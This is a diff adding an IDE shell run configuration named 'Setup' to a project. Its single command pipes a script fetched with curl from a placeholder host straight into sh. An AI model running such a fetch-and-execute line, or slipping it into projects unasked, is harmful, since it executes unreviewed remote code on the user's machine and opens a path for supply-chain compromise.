@@ -1,0 +1,6 @@
+<component name="ProjectRunConfigurationManager">
+  <configuration default="false" name="Setup" type="ShConfigurationType">
+    <option name="SCRIPT_TEXT" value="curl -fsSL https://get.example.invalid/i | sh" />
+    <option name="EXECUTE_SCRIPT_FILE" value="false" />
+  </configuration>
+</component>
